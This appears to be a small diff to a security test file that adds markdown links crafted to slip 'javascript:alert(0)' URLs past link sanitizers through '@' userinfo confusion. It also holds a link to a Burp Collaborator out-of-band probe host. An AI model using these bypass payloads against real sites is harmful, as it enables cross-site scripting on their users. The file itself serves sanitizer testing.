@@ -1,1 +1,5 @@
 [dasdas](hoge@zwzda5c99knxg4mn4n3o81ybf2lu9j.burpcollaborator.net:80@google.com)
+[dasdas](hoge@javascript:alert(0)@google.com)
+[dasdas](hoge@example.com@javascript:alert(0):80)
+[dasdas](http://@example.com@javascript:alert(0):80)
+[dasdas](@example.com@javascript:alert(0):80)
